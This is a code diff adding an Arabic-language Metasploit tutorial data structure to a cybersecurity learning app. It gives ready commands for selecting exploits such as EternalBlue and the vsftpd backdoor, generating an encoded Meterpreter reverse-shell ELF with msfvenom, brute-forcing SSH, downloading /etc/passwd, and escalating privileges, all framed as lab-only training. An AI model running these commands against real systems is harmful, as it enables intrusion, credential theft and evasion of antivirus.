@@ -955,6 +955,100 @@
     ]}
   ];
 
+  /* ---------- Metasploit detailed machine ---------- */
+  var MSF_PLAYBOOKS = [
+    { title: '📘 الأساسيات', steps: [
+      ['Metasploit بيعمل إيه', '', 'إطار عمل بيجمع الثغرات الجاهزة (exploits) والحمولات (payloads) وأدوات ما بعد الاختراق في مكان واحد، بدل ما تكتب كل هجوم من الصفر.'],
+      ['تشغيل الكونسول', 'msfconsole', 'بيفتح واجهة Metasploit. أول مرة بياخد وقت على ما يحمل الموديولات.'],
+      ['المساعدة', 'help', 'كل الأوامر الأساسية. وhelp وبعده اسم أمر بيشرح الأمر ده.'],
+      ['تحديث Metasploit', 'sudo apt update && sudo apt install metasploit-framework', 'على كالي التحديث بيجيب exploits جديدة'],
+      ['الخروج', 'exit', 'بيقفل الكونسول وينهي الجلسات المفتوحة'],
+      ['القاعدة الذهبية', '', 'كل اللي هنا على ماشينز اللاب بتاعتك بس. الـIP في الأوامر هو ماشين اللاب.']
+    ]},
+    { title: '🔍 البحث واختيار الموديول', steps: [
+      ['بحث عام', 'search vsftpd', 'بيدور في كل الموديولات بالكلمة دي'],
+      ['بحث بنوع', 'search type:exploit platform:linux', 'فلترة بالنوع والمنصة مع بعض'],
+      ['بحث برقم CVE', 'search cve:2017-0144', 'دي ثغرة EternalBlue المشهورة'],
+      ['اختيار موديول', 'use exploit/unix/ftp/vsftpd_234_backdoor', 'بعد الاختيار البرومبت بيتغير لاسم الموديول'],
+      ['معلومات الموديول', 'info', 'بيشرح الثغرة والأهداف المدعومة والمراجع. اقراه قبل ما تشغل أي حاجة.'],
+      ['الرجوع لورا', 'back', 'بيخرج من الموديول الحالي من غير ما يقفل الكونسول']
+    ]},
+    { title: '⚙️ الإعدادات Options', steps: [
+      ['عرض الإعدادات', 'show options', 'اللي عليها Required لازم تتملى قبل التشغيل'],
+      ['هدف الهجوم', 'set RHOSTS {IP}', 'عنوان ماشين اللاب اللي هتهاجمها'],
+      ['بورت الهدف', 'set RPORT 21', 'غالبًا بييجي جاهز صح من الموديول'],
+      ['عنوانك انت', 'set LHOST 192.168.56.1', 'العنوان اللي الشل العكسي هيتصل بيه — غيّره لعنوان جهازك على شبكة اللاب'],
+      ['بورت الاستماع', 'set LPORT 4444', 'البورت اللي هتستنى عليه الاتصال الراجع'],
+      ['إعداد عام لكل الموديولات', 'setg RHOSTS {IP}', 'بيفضل ثابت حتى لو غيرت الموديول — يوفر إعادة كتابة'],
+      ['مسح إعداد', 'unset RHOSTS', 'وبـunsetg للإعداد العام'],
+      ['التحقق قبل الهجوم', 'check', 'بعض الموديولات تقدر تقولك الهدف مصاب ولا لأ من غير هجوم كامل']
+    ]},
+    { title: '📦 الـPayloads', steps: [
+      ['Payload يعني إيه', '', 'الكود اللي بيتنفذ على الجهاز بعد نجاح الثغرة: شل عادي، أو Meterpreter، أو تنفيذ أمر واحد.'],
+      ['عرض المتاح للموديول', 'show payloads', 'مش كل payload ينفع مع كل exploit'],
+      ['اختيار Payload', 'set payload linux/x86/meterpreter/reverse_tcp', 'Meterpreter شل عكسي للينكس'],
+      ['Reverse مقابل Bind', '', 'Reverse: الجهاز المصاب بيتصل بيك (بيعدي من جدران حماية أكتر). Bind: الجهاز بيفتح بورت وانت تتصل بيه.'],
+      ['Staged مقابل Stageless', '', 'Staged بيبعت حتة صغيرة تجيب الباقي (meterpreter/reverse_tcp). Stageless كله في حتة واحدة (meterpreter_reverse_tcp).'],
+      ['تشغيل الهجوم', 'run', 'أو exploit — نفس النتيجة. وrun -j بيشغله في الخلفية.']
+    ]},
+    { title: '🛠️ msfvenom', steps: [
+      ['msfvenom بيعمل إيه', '', 'بيولّد ملفات payload جاهزة بصيغ مختلفة للتدريب في اللاب: ELF للينكس، EXE لويندوز، APK لأندرويد.'],
+      ['قائمة الـpayloads', 'msfvenom -l payloads', 'كل اللي يقدر يولده'],
+      ['توليد ELF للاب', 'msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.56.1 LPORT=4444 -f elf -o shell.elf', 'غيّر LHOST لعنوان جهازك'],
+      ['مستمع استقبال', 'use exploit/multi/handler', 'وبعدين set payload نفس اللي ولدته وset LHOST وLPORT ثم run'],
+      ['ترميز الـpayload', 'msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.56.1 LPORT=4444 -e x86/shikata_ga_nai -f elf -o shell.elf', 'الترميز بيغير شكل الكود — للتعليم وفهم كشف الأنتي فايرس']
+    ]},
+    { title: '🎛️ الجلسات Sessions', steps: [
+      ['عرض الجلسات', 'sessions', 'كل جلسة برقمها ونوعها والهدف'],
+      ['دخول جلسة', 'sessions -i 1', 'رقم الجلسة اللي عايز تتفاعل معاها'],
+      ['تعليق جلسة والرجوع', 'background', 'من جوه Meterpreter: بيرجعك للكونسول والجلسة تفضل عايشة'],
+      ['قفل جلسة', 'sessions -k 1', 'بينهي الجلسة رقم 1'],
+      ['ترقية شل عادي', 'sessions -u 1', 'بيحول الشل العادي لـMeterpreter لو أمكن']
+    ]},
+    { title: '🐚 أوامر Meterpreter', steps: [
+      ['أنا مين وعلى إيه', 'sysinfo', 'وبعده getuid لمعرفة المستخدم الحالي'],
+      ['تصفح الملفات', 'ls', 'وبعده cd للتنقل وpwd للمجلد الحالي'],
+      ['تنزيل ملف', 'download /etc/passwd', 'بينزله على جهازك من ماشين اللاب'],
+      ['رفع ملف', 'upload file.txt /tmp/', 'بيرفع ملف من جهازك لماشين اللاب'],
+      ['شل نظام عادي', 'shell', 'بيفتح شل لينكس عادي جوه الجلسة، وexit للرجوع'],
+      ['العمليات الشغالة', 'ps', 'كل العمليات وأرقامها — أساس الانتقال لعملية تانية'],
+      ['الانتقال لعملية', 'migrate 1234', 'بينقل الجلسة لعملية برقمها عشان ما تموتش لو العملية الأصلية قفلت'],
+      ['رفع الصلاحيات', 'getsystem', 'بيجرب طرق معروفة لرفع الصلاحيات على ويندوز اللاب'],
+      ['لقطة شبكة', 'ipconfig', 'عناوين الشبكة على الجهاز المصاب — بداية التحرك الجانبي']
+    ]},
+    { title: '🧰 موديولات مساعدة Auxiliary', steps: [
+      ['Auxiliary يعني إيه', '', 'موديولات مش هجوم مباشر: فحص، تخمين، جمع معلومات. نص شغل Metasploit الحقيقي منها.'],
+      ['فحص بورتات', 'use auxiliary/scanner/portscan/tcp', 'وبعدين set RHOSTS {IP} ثم run'],
+      ['فحص SMB', 'use auxiliary/scanner/smb/smb_version', 'بيعرف إصدار Samba على الهدف'],
+      ['كشف EternalBlue', 'use auxiliary/scanner/smb/smb_ms17_010', 'بيقولك الهدف مصاب ولا لأ من غير هجوم'],
+      ['تخمين SSH', 'use auxiliary/scanner/ssh/ssh_login', 'بيجرب يوزرز وكلمات مرور من ملفاتك على لابك'],
+      ['فحص FTP مجهول', 'use auxiliary/scanner/ftp/anonymous', 'بيشوف لو FTP بيقبل دخول من غير كلمة مرور']
+    ]},
+    { title: '🎯 هجمات اللاب المشهورة', steps: [
+      ['vsftpd Backdoor', 'use exploit/unix/ftp/vsftpd_234_backdoor', 'وبعدين set RHOSTS {IP} ثم run — شل root على طول'],
+      ['Samba usermap', 'use exploit/multi/samba/usermap_script', 'ثغرة Samba 3.0.x على Metasploitable'],
+      ['EternalBlue', 'use exploit/windows/smb/ms17_010_eternalblue', 'على ماشين ويندوز لاب مصابة بس'],
+      ['DistCC', 'use exploit/unix/misc/distcc_exec', 'تنفيذ أوامر عن بعد على بورت 3632'],
+      ['UnrealIRCd', 'use exploit/unix/irc/unreal_ircd_3281_backdoor', 'باب خلفي في سيرفر IRC قديم'],
+      ['Tomcat Manager', 'use exploit/multi/http/tomcat_mgr_upload', 'لو بيانات المدير افتراضية أو ضعيفة']
+    ]},
+    { title: '🗄️ قاعدة البيانات والمساحات', steps: [
+      ['حالة قاعدة البيانات', 'db_status', 'لازم تكون متصلة عشان تحفظ نتائج الفحص'],
+      ['فحص وحفظ تلقائي', 'db_nmap -sV {IP}', 'بيفحص بـNmap ويحفظ النتيجة جوه Metasploit'],
+      ['الأجهزة المحفوظة', 'hosts', 'كل الأجهزة اللي فحصتها قبل كده'],
+      ['الخدمات المحفوظة', 'services', 'البورتات والخدمات المكتشفة'],
+      ['مساحة عمل جديدة', 'workspace -a lab1', 'بيفصل شغل كل لاب عن التاني'],
+      ['التبديل بين المساحات', 'workspace lab1', 'وبـworkspace بس بتشوف الكل']
+    ]},
+    { title: '🩺 مشاكل وحلولها', steps: [
+      ['الهجوم فشل من غير رسالة', '', 'غالبًا LHOST غلط أو الهدف مش مصاب أصلًا. راجع info وshow options واتأكد من إصدار الخدمة بـNmap.'],
+      ['جلسة فتحت وقفلت بسرعة', '', 'الـpayload مش مناسب لمعمارية الهدف أو الأنتي فايرس قتله. جرّب payload تاني أو stageless.'],
+      ['No session was created', '', 'الثغرة ما نجحتش: إصدار مختلف، أو بورت مقفول، أو RHOSTS غلط. ابدأ بفحص Nmap من جديد.'],
+      ['الكونسول بطيء', 'msfconsole -q', 'الوضع الهادي من غير بانر — أسرع في الفتح'],
+      ['نسيت إعداداتك', 'show options', 'راجع كل قيمة قبل run، خصوصًا RHOSTS وLHOST']
+    ]}
+  ];
+
   /* ---------- command cheat sheet ---------- */
   var COMMANDS = [
     { cat: 'Nmap', title: 'اكتشاف أجهزة الشبكة', cmd: 'nmap -sn 192.168.1.0/24', desc: 'مين صاحي على الشبكة' },
@@ -1009,7 +1103,8 @@
     FAMOUS_ATTACKS: FAMOUS_ATTACKS,
     CTF_CHALLENGES: CTF_CHALLENGES, hashFlag: hashFlag,
     DEFENSE_PLAYBOOKS: DEFENSE_PLAYBOOKS,
-    CCNA_PLAYBOOKS: CCNA_PLAYBOOKS
+    CCNA_PLAYBOOKS: CCNA_PLAYBOOKS,
+    MSF_PLAYBOOKS: MSF_PLAYBOOKS
   };
   if (typeof module !== 'undefined' && module.exports) module.exports = api;
   global.CLLogic = api;
